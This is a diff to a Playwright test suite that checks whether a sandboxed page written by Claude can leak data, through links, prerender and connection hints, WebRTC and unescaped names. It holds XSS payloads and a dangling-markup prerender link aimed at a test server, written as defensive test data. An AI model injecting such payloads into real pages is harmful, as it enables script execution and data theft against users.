@@ -11,8 +11,8 @@
 import { mkdtemp, readFile, rm } from "node:fs/promises"
 import { tmpdir } from "node:os"
 import { join } from "node:path"
-import { chromium, expect, test, type BrowserContext, type Page } from "@playwright/test"
-import { APP_ORIGIN, clearMcp, innerFrame, signInWithGoogle } from "./helpers"
+import { chromium, expect, test, type BrowserContext, type Locator, type Page } from "@playwright/test"
+import { APP_ORIGIN, clearMcp, getAdminFirestore, innerFrame, signInWithGoogle } from "./helpers"
 import { ADMIN_EMAIL } from "./global-setup"
 import {
   hintAttempts,
@@ -20,6 +20,8 @@ import {
   navigationAttempt,
   NAVIGATIONS,
   Outside,
+  PRERENDER_WAYS,
+  prerenderAttempt,
   REQUEST_CHANNELS,
   requestAttempts,
   WEBRTC,
@@ -106,6 +108,18 @@ test.describe("A page by Claude can't get anything out", () => {
     await expect(innerFrame(page).locator("body[data-done]")).toHaveCount(1)
   })
 
+  test("by a hint to prerender a page", async () => {
+    test.setTimeout(120_000)
+    const open: string[] = []
+    for (const way of PRERENDER_WAYS) {
+      // Each its own address: it doesn't ask for the same one again so soon.
+      const { hits } = await control(prerenderAttempt(outside, way, `control-${way}`))
+      expect(hits).toContain(`control-${way}`)
+      if ((await real(prerenderAttempt(outside, way, way))).hits.length > 0) open.push(way)
+    }
+    expect(open).toEqual([])
+  })
+
   for (const channel of Object.keys(NAVIGATIONS)) {
     test(`by leaving the page: ${channel}`, async () => {
       const html = navigationAttempt(outside, channel)
@@ -113,6 +127,99 @@ test.describe("A page by Claude can't get anything out", () => {
       expect((await real(html)).hits).toEqual([])
     })
   }
+
+  // Real clicks: a modifier or the middle button opens a new tab, which
+  // neither the policy nor the sandbox has a say in.
+  const CLICKS: Record<string, Parameters<Locator["click"]>[0]> = {
+    middle: { button: "middle" },
+    Ctrl: { modifiers: ["Control"] },
+    Shift: { modifiers: ["Shift"] },
+    "Ctrl+Shift": { modifiers: ["Control", "Shift"] },
+    Alt: { modifiers: ["Alt"] },
+    left: {},
+  }
+  // By one name each, as the frame's page may not be read again after a click.
+  const LINKS: Record<string, (url: string) => string> = {
+    markup: (u) => `<a href="${u}"><b>x</b></a>`,
+    svg: (u) => `<svg width="50" height="50"><a href="${u}"><rect width="50" height="50"/></a></svg>`,
+    "animated svg": (u) =>
+      `<svg width="50" height="50"><a><set attributeName="href" to="${u}"/><rect width="50" height="50"/></a></svg>`,
+    "image map": (u) =>
+      `<img usemap="#m" width="50" height="50" src="data:image/gif;base64,R0lGODlhAQABAAAAACwAAAAAAQABAAA="><map name="m"><area href="${u}" coords="0,0,50,50"></map>`,
+    "set in a click": (u) =>
+      `<a id="l">x</a><script>l.onmousedown=l.onclick=l.onauxclick=()=>{l.href="${u}"}</script>`,
+    "in a shadow root": (u) =>
+      `<div id="s"></div><script>{const a=document.createElement("a");a.href="${u}";a.textContent="x";s.attachShadow({mode:"closed"}).append(a)}</script>`,
+  }
+
+  test("by a link the person clicks, however they click it", async () => {
+    test.setTimeout(180_000)
+    for (const [link, html] of Object.entries(LINKS)) {
+      const target = '<style>#t{display:inline-block;padding:0}</style><span id="t">'
+      const markup = target + html(`${outside.origin}/followed`) + "</span>"
+      outside.reset()
+      outside.pages.set("/page-link", markup)
+      const other = await context.newPage()
+      await other.goto(`${outside.origin}/page-link`)
+      await Promise.all([
+        context.waitForEvent("page"),
+        other.locator("#t").click({ button: "middle" }),
+      ])
+      await expect.poll(() => outside.hits, `${link}, without our frames`).toContain("followed")
+      for (const tab of context.pages()) if (tab !== page) await tab.close()
+
+      await real(markup)
+      for (const [how, options] of Object.entries(CLICKS)) {
+        await innerFrame(page).locator("#t").click(options)
+        await page.waitForTimeout(300)
+        expect(outside.hits, `${link}, ${how}`).toEqual([])
+        expect(context.pages().filter((tab) => tab.url() !== "about:blank"), how).toHaveLength(1)
+      }
+      // Nothing for "open in a new tab" either.
+      if (link === "markup") await expect(innerFrame(page).locator("a")).not.toHaveAttribute("href")
+    }
+  })
+
+  test("but a link within the page still works", async () => {
+    await real('<a href="#end">x</a><div style="height:3000px"></div><p id="end">Ende</p>')
+    await expect(innerFrame(page).getByText("Ende")).not.toBeInViewport()
+    await innerFrame(page).getByRole("link", { name: "x" }).click()
+    await expect(innerFrame(page).getByText("Ende")).toBeInViewport()
+  })
+
+  test("by a name that is markup, when Claude's code doesn't escape it", async () => {
+    const bruno = getAdminFirestore().doc("users/e2e-dir-bruno")
+    const { firstName } = (await bruno.get()).data()!
+    const act = "document.body.dataset.hit=1"
+    try {
+      for (const hostile of [
+        `<img src=x onerror="${act}">`,
+        `<svg onload="${act}"></svg>`,
+        `<details open ontoggle="${act}">x</details>`,
+        `<iframe srcdoc="<script>parent.postMessage(1,'*')</script>"></iframe>`,
+        // Would carry off whatever stands in the page up to the next quote.
+        `<link rel=prerender href='${outside.origin}/carried?`,
+      ]) {
+        await bruno.update({ firstName: hostile })
+        const render = `<ul id="out"></ul><p>'></p><script>
+          const { columns, rows } = oww.data.overdue
+          const person = columns.findIndex((c) => c.name === "userId")
+          out.innerHTML = rows.map((r) => "<li>" + r[person]?.label + "'></li>").join("")
+          out.insertAdjacentHTML("beforeend", rows.map((r) => "<li>" + r[person]?.label + "'></li>").join(""))
+          document.body.dataset.done = 1
+        </script>`
+        const { hits } = await real(render, { overdue: { collection: "overdue_bills" } })
+        expect(hits, hostile).toEqual([])
+        const claude = innerFrame(page)
+        await expect(claude.locator("body[data-done]"), "it did render").toHaveCount(1)
+        await expect(claude.locator("li").first()).toBeAttached()
+        await expect(claude.locator("[data-hit]"), hostile).toHaveCount(0)
+        await expect(claude.locator("iframe, link")).toHaveCount(0)
+      }
+    } finally {
+      await bruno.update({ firstName })
+    }
+  })
 
   test("by reading the app around it, or keeping something for later", async () => {
     const attempts: Record<string, string> = {
@@ -170,7 +277,7 @@ test.describe("A page by Claude can't get anything out", () => {
     )
     await expect(innerFrame(page).getByText("sent 17 with a name")).toBeVisible()
     const main = page.getByRole("main")
-    await expect(main.getByText("0 ausgewählt")).toBeVisible()
+    await expect(main.getByText("Auswahl ungültig")).toBeVisible()
     await expect(main.getByRole("button", { name: "An Claude übergeben" })).toBeDisabled()
 
     // An honest one still passes, once per record.
@@ -182,34 +289,36 @@ test.describe("A page by Claude can't get anything out", () => {
     await expect(main.getByText("1 ausgewählt")).toBeVisible()
   })
 
-  // --- What does get out. Accepted in the ADR; a change here, for better or
-  // worse, should be noticed.
+  // Neither the policy nor the sandbox has a word for these two. Our runtime
+  // makes them hard; that it stops every way we know doesn't mean there is no
+  // other (ADR-0055).
 
-  test("except over WebRTC, for who knows the one way left", async () => {
-    test.setTimeout(120_000)
+  test("over WebRTC", async () => {
+    test.setTimeout(180_000)
     const open: string[] = []
     for (const [i, [way, html]] of Object.entries(WEBRTC).entries()) {
       // Its own number only: the page before may still be trying.
       expect((await control(html(outside.udpPorts[i]))).udp, way).toContain(i)
       if ((await real(html(outside.udpPorts[i]))).udp.includes(i)) open.push(way)
     }
-    expect(open).toEqual(["declared shadow root, spelled in two halves"])
+    expect(open).toEqual([])
   })
 
-  test("except a host name in a connection hint", async () => {
+  test("by a host name in a connection hint", async () => {
     await close()
     const log = join(await mkdtemp(join(tmpdir(), "oww-mcp-netlog-")), "net.json")
     await open(log)
-    await real(hintAttempts())
+    await control(hintAttempts(`control.${LEAK_DOMAIN}`))
+    await real(hintAttempts(`real.${LEAK_DOMAIN}`))
     await expect(innerFrame(page).locator("body[data-done]")).toHaveCount(1)
     // The log is complete once the browser is closed.
     await context.close()
-    const asked = (await readFile(log, "utf8")).match(new RegExp(`[\\w-]+\\.${LEAK_DOMAIN}`, "g"))
+    const asked = (await readFile(log, "utf8")).match(
+      new RegExp(`[\\w-]+\\.\\w+\\.${LEAK_DOMAIN}`, "g"),
+    )
     await rm(log)
-    // Of a page's own script. The policy has no word for these.
-    expect([...new Set(asked)].sort()).toEqual([
-      `dns-prefetch.${LEAK_DOMAIN}`,
-      `preconnect.${LEAK_DOMAIN}`,
-    ])
+    expect([...new Set(asked)].sort()).toEqual(
+      ["dns-prefetch", "markup", "preconnect"].map((n) => `${n}.control.${LEAK_DOMAIN}`),
+    )
   })
 })
